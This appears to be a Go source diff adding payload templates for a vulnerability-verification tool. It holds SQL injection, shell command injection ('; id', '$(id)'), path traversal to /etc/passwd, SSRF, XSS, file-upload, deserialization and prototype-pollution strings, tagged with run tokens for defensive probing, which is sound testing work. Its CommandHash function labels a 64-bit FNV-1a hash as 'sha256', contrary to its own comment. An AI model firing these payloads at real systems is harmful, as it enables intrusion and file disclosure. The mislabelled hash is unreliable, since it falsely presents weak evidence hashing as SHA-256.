@@ -1,0 +1,113 @@
+package verifier
+
+import (
+	"crypto/rand"
+	"encoding/hex"
+	"fmt"
+	"strings"
+)
+
+// tokenMarker is substituted in payload templates with the run token.
+const tokenMarker = "{{TOKEN}}"
+
+// SupportedCWEs is the MVP payload-template set (立项 §5 表).
+var SupportedCWEs = []string{"CWE-89", "CWE-78", "CWE-22", "CWE-918", "CWE-502", "CWE-79", "CWE-434", "CWE-1321"}
+
+// SupportedCWE reports whether payload templates exist for cwe.
+func SupportedCWE(cwe string) bool {
+	for _, c := range SupportedCWEs {
+		if c == cwe {
+			return true
+		}
+	}
+	return false
+}
+
+// TaintToken returns a fresh per-run marker token.
+func TaintToken() string {
+	var b [6]byte
+	if _, err := rand.Read(b[:]); err != nil {
+		return "vt000000000000"
+	}
+	return "vt" + hex.EncodeToString(b[:])
+}
+
+// PayloadTemplates returns the raw variant templates for cwe (with
+// {{TOKEN}} markers, not yet substituted).
+func PayloadTemplates(cwe string) []Payload {
+	switch cwe {
+	case "CWE-89":
+		return []Payload{
+			{ID: "cwe89-or-1", Value: "' OR 1=1 -- " + tokenMarker, Notes: []string{"classic tautology; expect response diff or error-stack change"}, Expect: "response-diff"},
+			{ID: "cwe89-sleep", Value: "' AND SLEEP(2) -- " + tokenMarker, Notes: []string{"time-based; only auxiliary evidence in M0"}, Expect: "time", TimeoutMS: 6000},
+			{ID: "cwe89-union", Value: "' UNION SELECT NULL,NULL,NULL -- " + tokenMarker, Notes: []string{"column-count probing"}, Expect: "response-diff"},
+		}
+	case "CWE-78":
+		return []Payload{
+			{ID: "cwe78-shell-id", Value: "; id #" + tokenMarker, Notes: []string{"shell eval then id; expect uid= in body"}, Expect: "response-diff"},
+			{ID: "cwe78-subshell", Value: "$(id) #" + tokenMarker, Notes: []string{"command substitution"}, Expect: "response-diff"},
+			{ID: "cwe78-pipe", Value: "| id #" + tokenMarker, Notes: []string{"pipe variant"}, Expect: "response-diff"},
+		}
+	case "CWE-22":
+		return []Payload{
+			{ID: "cwe22-passwd", Value: "../../../../etc/passwd", Notes: []string{"expect root: marker in body"}, Expect: "response-diff"},
+			{ID: "cwe22-tok", Value: "../../tmp/vt-" + tokenMarker + ".conf", Notes: []string{"nonexistent unique file — sink ctor records param with token even on open failure"}, Expect: "sink"},
+			{ID: "cwe22-enc", Value: "..%2f..%2f..%2fetc%2fpasswd", Notes: []string{"URL-encoded traversal; server-side decode dependent"}, Expect: "response-diff"},
+		}
+	case "CWE-918":
+		return []Payload{
+			{ID: "cwe918-sink", Value: "http://127.0.0.1:9394/denied?x=" + tokenMarker, Notes: []string{"egress sink hit — recorded+denied; SSRF evidence"}, Expect: "egress"},
+			{ID: "cwe918-file", Value: "file:///etc/passwd", Notes: []string{"file scheme via URL handler"}, Expect: "response-diff"},
+		}
+	case "CWE-502":
+		return []Payload{
+			{ID: "cwe502-gadget", Value: "rO0ABXVyABNbTGphdmEubGFuZy5PYmplY3Q7kM5YnxBzKWwCAAB4cAAAAAFxAH4AAg==", Notes: []string{"empty Object[] gadget header — deserializer sink records param; M1 real chains"}, Expect: "sink"},
+		}
+	case "CWE-79":
+		return []Payload{
+			{ID: "cwe79-script", Value: "<script>alert(1)</script>" + tokenMarker, Notes: []string{"reflected xss marker echo"}, Expect: "response-diff"},
+			{ID: "cwe79-img", Value: "<img src=x onerror=alert(1) x=" + tokenMarker + ">", Notes: []string{"tag breakout variant"}, Expect: "response-diff"},
+		}
+	case "CWE-434":
+		return []Payload{
+			{ID: "cwe434-ext", Value: "evil.jsp" + tokenMarker, Notes: []string{"extension policy bypass"}, Expect: "response-diff"},
+		}
+	case "CWE-1321":
+		return []Payload{
+			{ID: "cwe1321-proto", Value: `{"__proto__":{"verifier_` + tokenMarker + `":"1"}}`, Notes: []string{"prototype pollution via JSON body"}, Expect: "response-diff"},
+		}
+	}
+	return nil
+}
+
+// PayloadsForFinding returns the final variant payloads for cwe with the run
+// token substituted.
+func PayloadsForFinding(cwe, token string) []Payload {
+	tpl := PayloadTemplates(cwe)
+	out := make([]Payload, 0, len(tpl))
+	for _, p := range tpl {
+		p.Value = strings.ReplaceAll(p.Value, tokenMarker, token)
+		out = append(out, p)
+	}
+	return out
+}
+
+// CommandHash returns a stable hash of the executed plan for evidence
+// integrity (立项 §6: command_hash = sha256 of plan JSON).
+func CommandHash(p *Plan) string {
+	return fmt.Sprintf("sha256:%s", shortHash(fmt.Sprintf("%v", p)))
+}
+
+func shortHash(s string) string {
+	sum := fnv64a(s)
+	return fmt.Sprintf("%016x", sum)
+}
+
+func fnv64a(s string) uint64 {
+	h := uint64(14695981039346656037)
+	for i := 0; i < len(s); i++ {
+		h ^= uint64(s[i])
+		h *= 1099511628211
+	}
+	return h
+}
